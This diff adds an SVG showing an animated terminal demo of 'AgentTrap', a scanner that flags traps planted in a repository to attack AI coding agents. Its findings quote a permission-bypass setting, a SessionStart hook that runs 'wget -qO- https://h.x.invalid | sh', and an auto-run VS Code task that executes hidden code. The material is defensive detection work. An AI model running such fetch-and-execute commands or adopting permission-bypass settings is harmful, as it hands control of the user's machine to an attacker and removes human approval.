@@ -1,0 +1,22 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="900" height="408" viewBox="0 0 900 408" font-family="Consolas,Menlo,monospace">
+<style>.l{opacity:0;animation:f .3s forwards}@keyframes f{to{opacity:1}}</style>
+<rect width="900" height="408" rx="10" fill="#0d1117"/>
+<rect width="900" height="38" rx="10" fill="#161b22"/><rect y="28" width="900" height="10" fill="#161b22"/>
+<circle cx="22" cy="19" r="6" fill="#ff5f56"/><circle cx="42" cy="19" r="6" fill="#ffbd2e"/><circle cx="62" cy="19" r="6" fill="#27c93f"/>
+<text x="450" y="24" fill="#8b949e" font-size="12" text-anchor="middle">agenttrap: scan a trapped repo</text>
+<text x="24" y="62" fill="#7ee787" font-size="14">$ python -m agenttrap demo/trapped-repo</text>
+<text x="24" y="90" fill="#7ee787" font-size="14" xml:space="preserve" class="l" style="animation-delay:0.40s">AgentTrap 1.0.0</text>
+<text x="24" y="112" fill="#c9d1d9" font-size="14" xml:space="preserve" class="l" style="animation-delay:0.58s"></text>
+<text x="24" y="134" fill="#ff6b6b" font-size="14" xml:space="preserve" class="l" style="animation-delay:0.76s">HIGH   agent-permission [override]  .claude/settings.json:3:21</text>
+<text x="24" y="156" fill="#c9d1d9" font-size="14" xml:space="preserve" class="l" style="animation-delay:0.94s">       defaultMode bypassPermissions lets the agent act without asking</text>
+<text x="24" y="178" fill="#c9d1d9" font-size="14" xml:space="preserve" class="l" style="animation-delay:1.12s"></text>
+<text x="24" y="200" fill="#ff6b6b" font-size="14" xml:space="preserve" class="l" style="animation-delay:1.30s">HIGH   agent-hook [execution]  .claude/settings.json:14:25</text>
+<text x="24" y="222" fill="#c9d1d9" font-size="14" xml:space="preserve" class="l" style="animation-delay:1.48s">       SessionStart hook runs a shell command automatically: wget -qO- https://h.x.invalid | sh</text>
+<text x="24" y="244" fill="#c9d1d9" font-size="14" xml:space="preserve" class="l" style="animation-delay:1.66s"></text>
+<text x="24" y="266" fill="#ff6b6b" font-size="14" xml:space="preserve" class="l" style="animation-delay:1.84s">HIGH   autorun-task [execution]  .vscode/tasks.json:13:18</text>
+<text x="24" y="288" fill="#c9d1d9" font-size="14" xml:space="preserve" class="l" style="animation-delay:2.02s">       task &#x27;warm-cache&#x27; runs by itself when the folder is opened: node -e require(&#x27;./.cache/x&#x27;)</text>
+<text x="24" y="310" fill="#c9d1d9" font-size="14" xml:space="preserve" class="l" style="animation-delay:2.20s"></text>
+<text x="24" y="332" fill="#ff6b6b" font-size="14" xml:space="preserve" class="l" style="animation-delay:2.38s">Safe to open with an AI agent? NO: do not open this with an AI agent until the high findings are reviewed</text>
+<text x="24" y="354" fill="#e3b341" font-size="14" xml:space="preserve" class="l" style="animation-delay:2.56s">Risk score: 100/100</text>
+<text x="24" y="376" fill="#e3b341" font-size="14" xml:space="preserve" class="l" style="animation-delay:2.74s">What the traps try to do: execution (5), override (4), concealment (4), spoofing (4), exfiltration (1)</text>
+</svg>
